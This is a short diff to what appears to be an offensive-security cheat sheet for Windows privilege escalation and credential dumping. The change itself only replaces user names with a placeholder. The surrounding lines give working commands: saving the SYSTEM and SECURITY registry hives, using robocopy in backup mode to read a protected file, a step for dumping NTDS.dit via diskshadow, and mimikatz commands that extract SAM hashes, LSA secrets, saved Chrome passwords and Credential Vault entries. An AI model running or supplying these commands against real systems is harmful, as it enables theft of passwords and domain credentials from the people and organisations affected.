@@ -79,7 +79,7 @@ reg save HKLM\SYSTEM C:\temp\SYSTEM
 reg save HKLM\SECURITY C:\temp\SECURITY
 
 # Read protected file via robocopy
-robocopy /b C:\Users\Administrator\Desktop C:\temp flag.txt
+robocopy /b C:\Users\<USER>\Desktop C:\temp flag.txt
 
 # Dump NTDS.dit via diskshadow + robocopy
 # 1. Create script.txt:
@@ -184,7 +184,7 @@ mimikatz# lsadump::sam
 mimikatz# lsadump::secrets
 
 # DPAPI — Chrome passwords
-mimikatz# dpapi::chrome /in:"C:\Users\user\AppData\Local\Google\Chrome\User Data\Default\Login Data"
+mimikatz# dpapi::chrome /in:"C:\Users\<USER>\AppData\Local\Google\Chrome\User Data\Default\Login Data"
 
 # Credential Vault
 mimikatz# vault::cred
